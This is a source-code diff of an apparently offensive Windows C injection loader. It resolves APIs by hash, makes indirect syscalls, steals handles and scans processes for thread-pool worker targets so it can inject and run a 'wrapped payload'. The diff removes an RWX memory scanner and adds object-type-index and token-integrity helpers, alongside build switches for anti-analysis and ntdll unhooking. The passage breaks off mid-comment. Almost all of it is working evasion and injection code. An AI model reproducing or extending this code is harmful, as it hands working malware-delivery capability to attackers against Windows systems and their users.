@@ -6,20 +6,10 @@
 
 // ==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==
 // Compiler Configuration
-
 //
-// When set to TRUE, the implementation spawns Writer and Flipper children with 
-// MITIGATION_POLICY_HARDENED and other hardening flags enabled.
+// SPAWN_HARDENED_CHILDREN, TNC_WAIT_TIMEOUT_MS, WL_DEBUG and every helper switch live in Generated.h:
+// whispergen.py bakes them per build (--no-harden, --timeout, --debug, --anti-*, --unhook-ntdll, --sleep-base).
 //
-#define SPAWN_HARDENED_CHILDREN TRUE
-
-//
-// When set to TRUE, the implementation scan each candidate target (in FindTpInjectTargetProcess) for a
-// reusable PAGE_EXECUTE_READWRITE region large enough to hold the wrapped payload.
-// If found, the Writer/Flipper children skip calling NtAllocateVirtualMemory and
-// NtProtectVirtualMemory against the target.
-//
-#define REUSE_RWX_REGIONS           TRUE
 
 // ==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==
 // Global Variables
@@ -28,6 +18,37 @@ API_IMPORTS         g_WinAPIs           = { 0 };
 NT_SYSCALLS         g_Syscalls          = { 0 };
 TP_INJECT_TARGET    g_tpInjectTarget    = { 0 };
 
+#if WL_IS_DLL
+HMODULE             g_hSelf             = NULL;      // DLL form: our own base (a DLL is not the process image)
+#endif
+
+//
+// Bounded wide append: copies pwszSrc at the cursor and advances it; FALSE when it does not fit.
+//
+static BOOL WlCatW(IN OUT PWSTR* ppwszDst, IN OUT PSIZE_T pcchLeft, IN PCWSTR pwszSrc)
+{
+    SIZE_T  cch = wcslen(pwszSrc);
+
+    if (cch >= *pcchLeft)
+        return FALSE;
+
+    memcpy(*ppwszDst, pwszSrc, cch * sizeof(WCHAR));
+    *ppwszDst  += cch;
+    *pcchLeft  -= cch;
+    return TRUE;
+}
+
+//
+// Pointer past the last L'\\' of a path (or the path itself when it has no separator).
+//
+static PWSTR WlBaseNameW(IN PWSTR pwszPath)
+{
+    PWSTR   pwszSlash = wcsrchr(pwszPath, L'\\');
+
+    return pwszSlash ? pwszSlash + 1 : pwszPath;
+}
+
+
 // ==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==
 
 #pragma region Initialization & Cleanup
@@ -35,7 +56,7 @@ TP_INJECT_TARGET    g_tpInjectTarget    = { 0 };
 //
 // Resolve every ntdll/kernel32 import by CRC-32B hash, initialize every indirect
 // syscall, and probe the three per-kind Tpp*CleanupGroupMemberVFuncs RVAs. Called
-// once from wmain before any role dispatch.
+// once from WlInitialize before any role dispatch.
 //
 static BOOL InitializeFunctionsGlobal()
 {
@@ -45,7 +66,7 @@ static BOOL InitializeFunctionsGlobal()
     DWORD   dwTppAlpcRva    = 0x00;
     DWORD   dwTppJobRva     = 0x00;
 
-    if (!(hKernel32Module = GetModuleHandleH(CRC32B_KERNEL32DLL)) || !(hNtdllModule = GetModuleHandleH(CRC32B_NTDLLDLL)))
+    if (!(hKernel32Module = GetModuleHandleH(WLH_KERNEL32DLL)) || !(hNtdllModule = GetModuleHandleH(WLH_NTDLLDLL)))
     {
         DBG("[!] GetModuleHandleH Failed To Resolve KERNEL32/NTDLL");
         return FALSE;
@@ -69,51 +90,63 @@ static BOOL InitializeFunctionsGlobal()
     } while (0)
 
     // --- kernel32 exports ---
-    RESOLVE_IMPORT(hKernel32Module, pGetThreadDescription,         CRC32B_GETTHREADDESCRIPTION);
+    RESOLVE_IMPORT(hKernel32Module, pGetThreadDescription,         WLH_GETTHREADDESCRIPTION);
 
     // --- ntdll Rtl helpers ---
-    RESOLVE_IMPORT(hNtdllModule,    pRtlFillMemory,                CRC32B_RTLFILLMEMORY);
-    RESOLVE_IMPORT(hNtdllModule,    pRtlMoveMemory,                CRC32B_RTLMOVEMEMORY);
-    RESOLVE_IMPORT(hNtdllModule,    pRtlCreateProcessParametersEx, CRC32B_RTLCREATEPROCESSPARAMETERSEX);
-    RESOLVE_IMPORT(hNtdllModule,    pRtlDestroyProcessParameters,  CRC32B_RTLDESTROYPROCESSPARAMETERS);
-    RESOLVE_IMPORT(hNtdllModule,    pRtlInitUnicodeString,         CRC32B_RTLINITUNICODESTRING);
+    RESOLVE_IMPORT(hNtdllModule,    pRtlFillMemory,                WLH_RTLFILLMEMORY);
+    RESOLVE_IMPORT(hNtdllModule,    pRtlMoveMemory,                WLH_RTLMOVEMEMORY);
+    RESOLVE_IMPORT(hNtdllModule,    pRtlCreateProcessParametersEx, WLH_RTLCREATEPROCESSPARAMETERSEX);
+    RESOLVE_IMPORT(hNtdllModule,    pRtlDestroyProcessParameters,  WLH_RTLDESTROYPROCESSPARAMETERS);
+    RESOLVE_IMPORT(hNtdllModule,    pRtlFreeHeap,                 WLH_RTLFREEHEAP);
 
     // --- ntdll Nt (Called Via APCs) ---
-    RESOLVE_IMPORT(hNtdllModule,    pNtSetEvent,                   CRC32B_NTSETEVENT);
-    RESOLVE_IMPORT(hNtdllModule,    pNtClose,                      CRC32B_NTCLOSE);
+    RESOLVE_IMPORT(hNtdllModule,    pNtSetEvent,                   WLH_NTSETEVENT);
+    RESOLVE_IMPORT(hNtdllModule,    pNtClose,                      WLH_NTCLOSE);
 
     // --- ntdll Tp non-syscall exports ---
-    RESOLVE_IMPORT(hNtdllModule,    pTpAllocIoCompletion,          CRC32B_TPALLOCIOCOMPLETION);
-    RESOLVE_IMPORT(hNtdllModule,    pTpAllocAlpcCompletion,        CRC32B_TPALLOCALPCCOMPLETION);
-    RESOLVE_IMPORT(hNtdllModule,    pTpAllocJobNotification,       CRC32B_TPALLOCJOBNOTIFICATION);
-    RESOLVE_IMPORT(hNtdllModule,    pTpReleaseIoCompletion,        CRC32B_TPRELEASEIOCOMPLETION);
-    RESOLVE_IMPORT(hNtdllModule,    pTpReleaseAlpcCompletion,      CRC32B_TPRELEASEALPCCOMPLETION);
-    RESOLVE_IMPORT(hNtdllModule,    pTpReleaseJobNotification,     CRC32B_TPRELEASEJOBNOTIFICATION);
+    RESOLVE_IMPORT(hNtdllModule,    pTpAllocIoCompletion,          WLH_TPALLOCIOCOMPLETION);
+    RESOLVE_IMPORT(hNtdllModule,    pTpAllocAlpcCompletion,        WLH_TPALLOCALPCCOMPLETION);
+    RESOLVE_IMPORT(hNtdllModule,    pTpAllocJobNotification,       WLH_TPALLOCJOBNOTIFICATION);
+    RESOLVE_IMPORT(hNtdllModule,    pTpReleaseIoCompletion,        WLH_TPRELEASEIOCOMPLETION);
+    RESOLVE_IMPORT(hNtdllModule,    pTpReleaseAlpcCompletion,      WLH_TPRELEASEALPCCOMPLETION);
+    RESOLVE_IMPORT(hNtdllModule,    pTpReleaseJobNotification,     WLH_TPRELEASEJOBNOTIFICATION);
 
     // --- Indirect syscalls ---
-    RESOLVE_SYSCALL(ntOpenProcess,                   CRC32B_NTOPENPROCESS);
-    RESOLVE_SYSCALL(ntQuerySystemInformation,        CRC32B_NTQUERYSYSTEMINFORMATION);
-    RESOLVE_SYSCALL(ntOpenThread,                    CRC32B_NTOPENTHREAD);
-    RESOLVE_SYSCALL(ntQueryInformationProcess,       CRC32B_NTQUERYINFORMATIONPROCESS);
-    RESOLVE_SYSCALL(ntClose,                         CRC32B_NTCLOSE);
-    RESOLVE_SYSCALL(ntQueryVirtualMemory,            CRC32B_NTQUERYVIRTUALMEMORY);
-    RESOLVE_SYSCALL(ntAllocateVirtualMemory,         CRC32B_NTALLOCATEVIRTUALMEMORY);
-    RESOLVE_SYSCALL(ntQueueApcThread,                CRC32B_NTQUEUEAPCTHREAD);
-    RESOLVE_SYSCALL(ntProtectVirtualMemory,          CRC32B_NTPROTECTVIRTUALMEMORY);
-    RESOLVE_SYSCALL(ntCreateUserProcess,             CRC32B_NTCREATEUSERPROCESS);
-    RESOLVE_SYSCALL(ntAlertThread,                   CRC32B_NTALERTTHREAD);
-    RESOLVE_SYSCALL(ntSetInformationThread,          CRC32B_NTSETINFORMATIONTHREAD);
-    RESOLVE_SYSCALL(ntReadVirtualMemory,             CRC32B_NTREADVIRTUALMEMORY);
-    RESOLVE_SYSCALL(ntCreateEvent,                   CRC32B_NTCREATEEVENT);
-    RESOLVE_SYSCALL(ntDuplicateObject,               CRC32B_NTDUPLICATEOBJECT);
-    RESOLVE_SYSCALL(ntWaitForSingleObject,           CRC32B_NTWAITFORSINGLEOBJECT);
-    RESOLVE_SYSCALL(ntSetIoCompletion,               CRC32B_NTSETIOCOMPLETION);
-    RESOLVE_SYSCALL(ntQueryInformationWorkerFactory, CRC32B_NTQUERYINFORMATIONWORKERFACTORY);
-    RESOLVE_SYSCALL(ntQueryInformationThread,        CRC32B_NTQUERYINFORMATIONTHREAD);
+    RESOLVE_SYSCALL(ntOpenProcess,                   WLH_NTOPENPROCESS);
+    RESOLVE_SYSCALL(ntQuerySystemInformation,        WLH_NTQUERYSYSTEMINFORMATION);
+    RESOLVE_SYSCALL(ntOpenThread,                    WLH_NTOPENTHREAD);
+    RESOLVE_SYSCALL(ntQueryInformationProcess,       WLH_NTQUERYINFORMATIONPROCESS);
+    RESOLVE_SYSCALL(ntClose,                         WLH_NTCLOSE);
+    RESOLVE_SYSCALL(ntQueryVirtualMemory,            WLH_NTQUERYVIRTUALMEMORY);
+    RESOLVE_SYSCALL(ntAllocateVirtualMemory,         WLH_NTALLOCATEVIRTUALMEMORY);
+    RESOLVE_SYSCALL(ntQueueApcThread,                WLH_NTQUEUEAPCTHREAD);
+    RESOLVE_SYSCALL(ntProtectVirtualMemory,          WLH_NTPROTECTVIRTUALMEMORY);
+    RESOLVE_SYSCALL(ntCreateUserProcess,             WLH_NTCREATEUSERPROCESS);
+    RESOLVE_SYSCALL(ntAlertThread,                   WLH_NTALERTTHREAD);
+    RESOLVE_SYSCALL(ntSetInformationThread,          WLH_NTSETINFORMATIONTHREAD);
+    RESOLVE_SYSCALL(ntReadVirtualMemory,             WLH_NTREADVIRTUALMEMORY);
+    RESOLVE_SYSCALL(ntCreateEvent,                   WLH_NTCREATEEVENT);
+    RESOLVE_SYSCALL(ntDuplicateObject,               WLH_NTDUPLICATEOBJECT);
+    RESOLVE_SYSCALL(ntWaitForSingleObject,           WLH_NTWAITFORSINGLEOBJECT);
+    RESOLVE_SYSCALL(ntSetIoCompletion,               WLH_NTSETIOCOMPLETION);
+    RESOLVE_SYSCALL(ntQueryInformationWorkerFactory, WLH_NTQUERYINFORMATIONWORKERFACTORY);
+    RESOLVE_SYSCALL(ntQueryInformationThread,        WLH_NTQUERYINFORMATIONTHREAD);
 
-    RESOLVE_SYSCALL(ntCreateNamedPipeFile,           CRC32B_NTCREATENAMEDPIPEFILE);
-    RESOLVE_SYSCALL(ntCreateJobObject,               CRC32B_NTCREATEJOBOBJECT);
-    RESOLVE_SYSCALL(ntAlpcCreatePort,                CRC32B_NTALPCCREATEPORT);
+    RESOLVE_SYSCALL(ntCreateNamedPipeFile,           WLH_NTCREATENAMEDPIPEFILE);
+    RESOLVE_SYSCALL(ntCreateJobObject,               WLH_NTCREATEJOBOBJECT);
+    RESOLVE_SYSCALL(ntAlpcCreatePort,                WLH_NTALPCCREATEPORT);
+
+    RESOLVE_SYSCALL(ntFreeVirtualMemory,              WLH_NTFREEVIRTUALMEMORY);
+    RESOLVE_SYSCALL(ntDelayExecution,                 WLH_NTDELAYEXECUTION);
+    RESOLVE_SYSCALL(ntGetContextThread,               WLH_NTGETCONTEXTTHREAD);
+    RESOLVE_SYSCALL(ntOpenFile,                       WLH_NTOPENFILE);
+    RESOLVE_SYSCALL(ntQueryVolumeInformationFile,     WLH_NTQUERYVOLUMEINFORMATIONFILE);
+    RESOLVE_SYSCALL(ntOpenSymbolicLinkObject,         WLH_NTOPENSYMBOLICLINKOBJECT);
+    RESOLVE_SYSCALL(ntQuerySymbolicLinkObject,        WLH_NTQUERYSYMBOLICLINKOBJECT);
+    RESOLVE_SYSCALL(ntCreateIoCompletion,            WLH_NTCREATEIOCOMPLETION);
+    RESOLVE_SYSCALL(ntCreateWorkerFactory,           WLH_NTCREATEWORKERFACTORY);
+    RESOLVE_SYSCALL(ntOpenProcessToken,              WLH_NTOPENPROCESSTOKEN);
+    RESOLVE_SYSCALL(ntQueryInformationToken,         WLH_NTQUERYINFORMATIONTOKEN);
 
 #undef RESOLVE_IMPORT
 #undef RESOLVE_SYSCALL
@@ -130,9 +163,9 @@ static BOOL InitializeFunctionsGlobal()
         return FALSE;
     }
 
-    DBG("[v] TppIopCleanupGroupMemberVFuncs   RVA: 0x%0.8X", dwTppIoRva);
-    DBG("[v] TppAlpcpCleanupGroupMemberVFuncs RVA: 0x%0.8X", dwTppAlpcRva);
-    DBG("[v] TppJobpCleanupGroupMemberVFuncs  RVA: 0x%0.8X", dwTppJobRva);
+    DBG("[v] TppIopCleanupGroupMemberVFuncs   RVA: 0x%.8X", (UINT)(dwTppIoRva));
+    DBG("[v] TppAlpcpCleanupGroupMemberVFuncs RVA: 0x%.8X", (UINT)(dwTppAlpcRva));
+    DBG("[v] TppJobpCleanupGroupMemberVFuncs  RVA: 0x%.8X", (UINT)(dwTppJobRva));
 
     g_WinAPIs.pTppIopCleanupGroupMemberVFuncs   = (PVOID)((PBYTE)hNtdllModule + dwTppIoRva);
     g_WinAPIs.pTppAlpcpCleanupGroupMemberVFuncs = (PVOID)((PBYTE)hNtdllModule + dwTppAlpcRva);
@@ -164,7 +197,7 @@ static VOID CleanupTpInjectTarget()
         (VOID)INVOKE_SYSCALL(g_tpInjectTarget.hProcess);
     }
 
-    RtlZeroMemory(&g_tpInjectTarget, sizeof(g_tpInjectTarget));
+    memset(&g_tpInjectTarget, 0, sizeof(g_tpInjectTarget));
 }
 
 #pragma endregion   // Initialization & Cleanup
@@ -189,8 +222,8 @@ static BOOL ReadRemoteQword(IN HANDLE hProcess, IN PVOID pRemoteAddress, OUT PUL
     ntStatus = (NTSTATUS)INVOKE_SYSCALL(hProcess, pRemoteAddress, pOutValue, (ULONG_PTR)sizeof(ULONGLONG), &cbNumberOfBytesRead);
     if (!NT_SUCCESS(ntStatus) || cbNumberOfBytesRead != sizeof(ULONGLONG))
     {
-        DBG("[!] NtReadVirtualMemory Failed With Error: 0x%0.8X", ntStatus);
-        DBG("[i] NtReadVirtualMemory Read %lu/%lu @ 0x%p", cbNumberOfBytesRead, sizeof(ULONGLONG), pRemoteAddress);
+        DBG("[!] NtReadVirtualMemory Failed With Error: 0x%.8X", (UINT)(ntStatus));
+        DBG("[i] NtReadVirtualMemory Read %lu/%lu @ 0x%p", (ULONG)(cbNumberOfBytesRead), (ULONG)(sizeof(ULONGLONG)), pRemoteAddress);
         return FALSE;
     }
     return TRUE;
@@ -229,7 +262,7 @@ static BOOL FindPoolObjectInTargetPool(IN HANDLE hProcess, IN PVOID pTpPoolVA)
     if (!hProcess || !pTpPoolVA)
         return FALSE;
 
-    // Reset only the pool-object fields; leave process/thread/RWX state alone.
+    // Reset only the pool-object fields; leave process/thread state alone.
     g_tpInjectTarget.TpObjectFound       = TpObjectKindNone;
     g_tpInjectTarget.pOuterBase          = NULL;
     g_tpInjectTarget.pTpDirectVA         = NULL;
@@ -330,76 +363,6 @@ static BOOL FindPoolObjectInTargetPool(IN HANDLE hProcess, IN PVOID pTpPoolVA)
 // ==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==
 // ==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==
 
-#pragma region RWX Region Scanner
-//
-// Walk the target's user-mode VA looking for a region we can REUSE instead of
-// allocating a fresh one. A region qualifies when it is:
-//
-//   - MEM_COMMIT                       (not reserved, not free)
-//   - MEM_PRIVATE                      (reject MEM_IMAGE and MEM_MAPPED)
-//   - PAGE_EXECUTE_READWRITE
-//   - RegionSize >= cbRequired
-//
-// First match wins (short-circuit scan).
-//
-// Caveat: a reused RWX region may be an active JIT code cache. Overwriting
-// bytes in it mid-execution can crash the host.
-//
-// FindRwxRegionInTarget is called by FindTpInjectTargetProcess.
-//
-static BOOL FindRwxRegionInTarget(IN HANDLE hProcess, IN SIZE_T cbRequired, OUT PVOID* ppRwxBase, OUT PSIZE_T pcbRwxSize)
-{
-    MEMORY_BASIC_INFORMATION    MbiRegion = { 0 };
-    ULONG_PTR                   uCursor = 0x00;
-    ULONG_PTR                   uUserLimit = 0x00007FFFFFFE0000ULL;      // x64 user-mode ceiling
-    NTSTATUS                    ntStatus = STATUS_SUCCESS;
-    SIZE_T                      sReturnLength = 0x00;
-    ULONG                       uProtMask = ~((ULONG)(PAGE_GUARD | PAGE_NOCACHE | PAGE_WRITECOMBINE));
-    ULONG                       uQueries = 0x00;
-
-    if (!hProcess || !cbRequired || !ppRwxBase || !pcbRwxSize)
-        return FALSE;
-
-    *ppRwxBase = NULL;
-    *pcbRwxSize = 0x00;
-
-    while (uCursor < uUserLimit)
-    {
-        RtlZeroMemory(&MbiRegion, sizeof(MbiRegion));
-
-        INITIALIZE_SYSCALL(g_Syscalls.ntQueryVirtualMemory);
-        ntStatus = (NTSTATUS)INVOKE_SYSCALL(hProcess, (PVOID)uCursor, MemoryBasicInformation, &MbiRegion, sizeof(MbiRegion), &sReturnLength);
-        if (!NT_SUCCESS(ntStatus))
-            break;
-
-        uQueries++;
-
-        if (MbiRegion.State == MEM_COMMIT && MbiRegion.Type == MEM_PRIVATE &&
-            (MbiRegion.Protect & uProtMask) == PAGE_EXECUTE_READWRITE && MbiRegion.RegionSize >= cbRequired)
-        {
-            *ppRwxBase = MbiRegion.BaseAddress;
-            *pcbRwxSize = MbiRegion.RegionSize;
-
-            DBG("[+] Reusable RWX Region Found: 0x%p (%lu bytes, Protect=0x%08X, Type=0x%08X) After %lu Queries",
-                MbiRegion.BaseAddress, (ULONG)MbiRegion.RegionSize, MbiRegion.Protect, MbiRegion.Type, uQueries);
-            return TRUE;
-        }
-
-        if (MbiRegion.RegionSize == 0x00)
-            break;
-
-        uCursor = (ULONG_PTR)MbiRegion.BaseAddress + MbiRegion.RegionSize;
-    }
-
-    DBG("[-] No Reusable RWX Region Found (Queries=%lu, cbRequired=%lu bytes)", uQueries, (ULONG)cbRequired);
-    return FALSE;
-}
-
-#pragma endregion   // RWX Region Scanner
-
-// ==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==
-// ==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==
-
 #pragma region Target Discovery
 
 //
@@ -449,6 +412,131 @@ static HANDLE StealHandleOfIndexType(IN PSYSTEM_HANDLE_INFORMATION_EX pHandles, 
     return NULL;
 }
 
+//
+// FindTpInjectTargetProcess helper.
+//
+// nt!ObTypeIndexTable slots differ between Windows builds (the enum in InternalStructures.h is one build's
+// table). Create one IoCompletion and one TpWorkerFactory in this process, then read the type index of our
+// own two handles back from the system handle table. FALSE: the caller keeps the defaults.
+//
+#ifndef IO_COMPLETION_ALL_ACCESS
+#define IO_COMPLETION_ALL_ACCESS                   (STANDARD_RIGHTS_REQUIRED | SYNCHRONIZE | 0x3)
+#endif
+static BOOL WlQueryTypeIndexes(OUT PUSHORT pusWorkerFactory, OUT PUSHORT pusIoCompletion)
+{
+    PSYSTEM_HANDLE_INFORMATION_EX   pHandles           = NULL;
+    HANDLE                          hIoCompletion       = NULL;
+    HANDLE                          hWorkerFactory      = NULL;
+    DWORD                           dwSelfPid           = NtCurrentProcessId();
+    NTSTATUS                        ntStatus            = STATUS_UNSUCCESSFUL;
+    BOOL                            bResult             = FALSE;
+
+    INITIALIZE_SYSCALL(g_Syscalls.ntCreateIoCompletion);
+    ntStatus = (NTSTATUS)INVOKE_SYSCALL(&hIoCompletion, (ULONG_PTR)IO_COMPLETION_ALL_ACCESS, NULL, (ULONG_PTR)0);
+
+    if (NT_SUCCESS(ntStatus))
+    {
+        INITIALIZE_SYSCALL(g_Syscalls.ntCreateWorkerFactory);
+        ntStatus = (NTSTATUS)INVOKE_SYSCALL(&hWorkerFactory, (ULONG_PTR)THREAD_ALL_ACCESS, NULL, hIoCompletion, NtCurrentProcess(),
+                                            NULL, NULL, (ULONG_PTR)0, (SIZE_T)0, (SIZE_T)0);
+    }
+
+    if (NT_SUCCESS(ntStatus) && hIoCompletion && hWorkerFactory &&
+        RunNtQuerySystemInformation((PVOID*)&pHandles, SystemExtendedHandleInformation))
+    {
+        for (ULONG_PTR i = 0; i < pHandles->NumberOfHandles; i++)
+        {
+            PSYSTEM_HANDLE_TABLE_ENTRY_INFO_EX pEntry = &pHandles->Handles[i];
+
+            if ((DWORD)(ULONG_PTR)pEntry->UniqueProcessId != dwSelfPid)
+                continue;
+
+            if (pEntry->HandleValue == (ULONG_PTR)hWorkerFactory)
+                *pusWorkerFactory = pEntry->ObjectTypeIndex;
+            else if (pEntry->HandleValue == (ULONG_PTR)hIoCompletion)
+                *pusIoCompletion = pEntry->ObjectTypeIndex;
+        }
+
+        bResult = (*pusWorkerFactory && *pusIoCompletion) ? TRUE : FALSE;
+    }
+
+    if (!bResult)
+    {
+        DBG("[!] Object Type Index Resolution Failed With Error: 0x%.8X", (UINT)(ntStatus));
+    }
+
+    if (hWorkerFactory)
+    {
+        INITIALIZE_SYSCALL(g_Syscalls.ntClose);
+        (VOID)INVOKE_SYSCALL(hWorkerFactory);
+    }
+
+    if (hIoCompletion)
+    {
+        INITIALIZE_SYSCALL(g_Syscalls.ntClose);
+        (VOID)INVOKE_SYSCALL(hIoCompletion);
+    }
+
+    if (pHandles)
+        WlFreeLocal(pHandles, 0);
+
+    return bResult;
+}
+
+#if WL_INTERACTIVE
+//
+// --interactive rule 2: a process outside an app container at exactly medium integrity is a desktop program of
+// the signed-in user: it can show windows on the session's desktop and start a program for it. Elevated and
+// system processes (which an elevated loader could open) are left alone. Fail closed on unreadable tokens.
+//
+#define WL_TOKEN_QUERY                        0x0008
+#define WL_TOKEN_INTEGRITY_LEVEL              25      // TOKEN_INFORMATION_CLASS
+#define WL_TOKEN_IS_APP_CONTAINER             29
+#define WL_SECURITY_MANDATORY_MEDIUM_RID      0x00002000
+#define WL_SECURITY_MANDATORY_HIGH_RID        0x00003000
+static BOOL WlCanShowUi(IN HANDLE hProcess)
+{
+    HANDLE          hToken          = NULL;
+    ULONG           uIsAppContainer = 1;
+    ULONG           uRet            = 0;
+    ULONGLONG       Buf[8]          = { 0 };             // TOKEN_MANDATORY_LABEL followed by its SID
+    PVOID           pSid            = NULL;
+    NTSTATUS        ntStatus;
+    BOOL            bResult         = FALSE;
+
+    INITIALIZE_SYSCALL(g_Syscalls.ntOpenProcessToken);
+    ntStatus = (NTSTATUS)INVOKE_SYSCALL(hProcess, (ULONG_PTR)WL_TOKEN_QUERY, &hToken);
+    if (!NT_SUCCESS(ntStatus))
+        return FALSE;
+
+    INITIALIZE_SYSCALL(g_Syscalls.ntQueryInformationToken);
+    ntStatus = (NTSTATUS)INVOKE_SYSCALL(hToken, (ULONG_PTR)WL_TOKEN_IS_APP_CONTAINER, &uIsAppContainer, (ULONG_PTR)sizeof(uIsAppContainer), &uRet);
+
+    if (NT_SUCCESS(ntStatus) && !uIsAppContainer)
+    {
+        ntStatus = (NTSTATUS)INVOKE_SYSCALL(hToken, (ULONG_PTR)WL_TOKEN_INTEGRITY_LEVEL, Buf, (ULONG_PTR)sizeof(Buf), &uRet);
+        if (NT_SUCCESS(ntStatus))
+        {
+            PUCHAR  pucSid      = NULL;
+            UCHAR   ucSubAuths  = 0;
+
+            memcpy(&pSid, Buf, sizeof(pSid));                                // Label.Sid (the struct's first field)
+            pucSid     = (PUCHAR)pSid;
+            ucSubAuths = pucSid ? pucSid[1] : 0;                             // SID.SubAuthorityCount
+            if (ucSubAuths)
+            {
+                ULONG ulIntegrityRid = *(PULONG)(pucSid + 8 + 4 * (ucSubAuths - 1));   // last sub-authority = integrity level
+                bResult = (ulIntegrityRid >= WL_SECURITY_MANDATORY_MEDIUM_RID && ulIntegrityRid < WL_SECURITY_MANDATORY_HIGH_RID) ? TRUE : FALSE;
+            }
+        }
+    }
+
+    INITIALIZE_SYSCALL(g_Syscalls.ntClose);
+    (VOID)INVOKE_SYSCALL(hToken);
+    return bResult;
+}
+#endif
+
 
 //
 // FindTpInjectTargetProcess helper.
@@ -478,7 +566,7 @@ static BOOL QueryWorkerFactoryStartParameter(IN HANDLE hFactory, OUT PVOID* ppTp
     ntStatus = (NTSTATUS)INVOKE_SYSCALL(hFactory, (ULONG_PTR)WorkerFactoryBasicInformation, &Info, (ULONG_PTR)sizeof(Info), &uReturned);
     if (!NT_SUCCESS(ntStatus))
     {
-        DBG("[!] NtQueryInformationWorkerFactory Failed With Error: 0x%0.8X", ntStatus);
+        DBG("[!] NtQueryInformationWorkerFactory Failed With Error: 0x%.8X", (UINT)(ntStatus));
         return FALSE;
     }
 
@@ -531,7 +619,7 @@ static BOOL IsThreadTppWorker(IN HANDLE hThread, IN PVOID pExpectedStartRoutine,
     ntStatus = (NTSTATUS)INVOKE_SYSCALL(hThread, (ULONG_PTR)ThreadQuerySetWin32StartAddress, &pActualStart, (ULONG_PTR)sizeof(pActualStart), &uReturned);
     if (!NT_SUCCESS(ntStatus) || uReturned != sizeof(pActualStart))
     {
-        DBG("[!] NtQueryInformationThread [ThreadQuerySetWin32StartAddress] Failed With Error: 0x%0.8X", ntStatus);
+        DBG("[!] NtQueryInformationThread [ThreadQuerySetWin32StartAddress] Failed With Error: 0x%.8X", (UINT)(ntStatus));
         return FALSE;
     }
 
@@ -541,109 +629,22 @@ static BOOL IsThreadTppWorker(IN HANDLE hThread, IN PVOID pExpectedStartRoutine,
     return (pActualStart == pExpectedStartRoutine) ? TRUE : FALSE;
 }
 
-//
-// FindTpInjectTargetProcess helper.
-// 
-// NtQuerySystemInformation(SystemInformation) wrapper. Dry-run to size the buffer,
-// then grow it on STATUS_INFO_LENGTH_MISMATCH until the call succeeds.
-//
-static BOOL RunNtQuerySystemInformation(OUT PVOID* ppSystemInformation, IN SYSTEM_INFORMATION_CLASS SystemInformation)
-{
-    PVOID       pBuffer     = NULL;
-    PVOID       pTmp        = NULL;
-    ULONG       uBufferSize = 0x00;
-    NTSTATUS    ntStatus    = STATUS_SUCCESS;
-    BOOL        bResult     = FALSE;
-
-    if (!ppSystemInformation)
-        return FALSE;
-
-    *ppSystemInformation = NULL;
-
-    // Dry-run to size the buffer.
-    INITIALIZE_SYSCALL(g_Syscalls.ntQuerySystemInformation);
-    ntStatus = (NTSTATUS)INVOKE_SYSCALL(SystemInformation, NULL, 0, &uBufferSize);
-    if (!NT_SUCCESS(ntStatus) && ntStatus != STATUS_INFO_LENGTH_MISMATCH)
-    {
-        DBG("[!] NtQuerySystemInformation Dry Run Failed With Error: 0x%0.8X", ntStatus);
-        goto _END_OF_FUNC;
-    }
-
-    if (!(pBuffer = HeapAlloc(GetProcessHeap(), HEAP_ZERO_MEMORY, uBufferSize)))
-    {
-        DBG("[!] HeapAlloc Failed With Error: %lu", GetLastError());
-        goto _END_OF_FUNC;
-    }
-
-    // Keep growing the heap until it fits.
-    while (TRUE)
-    {
-        INITIALIZE_SYSCALL(g_Syscalls.ntQuerySystemInformation);
-        ntStatus = (NTSTATUS)INVOKE_SYSCALL(SystemInformation, pBuffer, uBufferSize, &uBufferSize);
-        if (ntStatus != STATUS_INFO_LENGTH_MISMATCH)
-            break;
-
-#define GROWTH_FACTOR 2
-        uBufferSize *= GROWTH_FACTOR;
-#undef GROWTH_FACTOR
-
-        if (!(pTmp = HeapReAlloc(GetProcessHeap(), HEAP_ZERO_MEMORY, pBuffer, uBufferSize)))
-        {
-            DBG("[!] HeapReAlloc Failed With Error: %lu", GetLastError());
-            goto _END_OF_FUNC;
-        }
-        pBuffer = pTmp;
-    }
-
-    if (!NT_SUCCESS(ntStatus))
-    {
-        DBG("[!] NtQuerySystemInformation Failed With Error: 0x%0.8X", ntStatus);
-        goto _END_OF_FUNC;
-    }
-
-    *ppSystemInformation = pBuffer;
-    bResult = TRUE;
-
-_END_OF_FUNC:
-    if (!bResult && pBuffer)
-        HeapFree(GetProcessHeap(), 0x00, pBuffer);
-    return bResult;
-}
-
 
 //
 // Scans the system for a candidate that satisfies all of the following:
 //   (a) is 64-bit (not WoW64)
-//   (b) has at least one parked pool worker (ThreadState == Waiting && WaitReason == WrQueue)
-//   (c) can be opened with process inject rights
-//   (d) exposes a TpWorkerFactory handle we can duplicate (so we can get its TP_POOL VA)
-//   (e) has at least one TP_IO, TP_ALPC, or TP_JOB inside that pool
-//   (f) exposes an IoCompletion handle we can duplicate (so we can fire the Callback)
-//   (g) has at least one WrQueue thread whose Win32StartAddress matches the factory's StartRoutine (ntdll!TppWorkerThread)
+//   (b) matches the generated selection rules (WL_TARGET_HASHES / WL_EXCLUDE_HASHES: hashed base image names)
+//   (c) has at least one parked pool worker (ThreadState == Waiting && WaitReason == WrQueue)
+//   (d) can be opened with process inject rights
+//   (e) exposes a TpWorkerFactory handle we can duplicate (so we can get its TP_POOL VA)
+//   (f) has at least one TP_IO, TP_ALPC, or TP_JOB inside that pool
